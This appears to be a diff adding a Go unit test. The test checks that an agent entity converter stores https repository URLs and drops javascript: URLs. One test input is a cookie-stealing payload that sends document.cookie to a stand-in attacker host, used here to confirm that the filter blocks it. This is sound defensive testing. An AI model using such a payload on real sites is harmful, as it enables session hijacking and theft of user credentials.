@@ -141,3 +141,34 @@ func TestYamlAgentToEntity_IntCustomPropertyOutOfRangeFallsBackToString(t *testi
 	require.NotNil(t, prop.StringValue)
 	assert.Equal(t, "3000000000", *prop.StringValue)
 }
+
+func TestYamlAgentToEntity_RepositoryUrlSchemeValidation(t *testing.T) {
+	findProp := func(t *testing.T, agent models.Agent, name string) *string {
+		t.Helper()
+		properties := agent.GetProperties()
+		require.NotNil(t, properties)
+		for _, prop := range *properties {
+			if prop.Name == name {
+				return prop.StringValue
+			}
+		}
+		return nil
+	}
+
+	t.Run("https repositoryUrl is stored", func(t *testing.T) {
+		url := "https://github.com/example/agent"
+		entity := yamlAgentToEntity(yamlAgent{Name: "my-agent", RepositoryUrl: &url}, "my-source")
+
+		value := findProp(t, entity, "repositoryUrl")
+		require.NotNil(t, value)
+		assert.Equal(t, url, *value)
+	})
+
+	t.Run("javascript repositoryUrl is dropped", func(t *testing.T) {
+		url := "javascript:fetch('https://attacker.example/'+document.cookie)"
+		entity := yamlAgentToEntity(yamlAgent{Name: "my-agent", RepositoryUrl: &url}, "my-source")
+
+		assert.Nil(t, findProp(t, entity, "repositoryUrl"),
+			"a javascript: repositoryUrl must not be served to clients as a link target")
+	})
+}
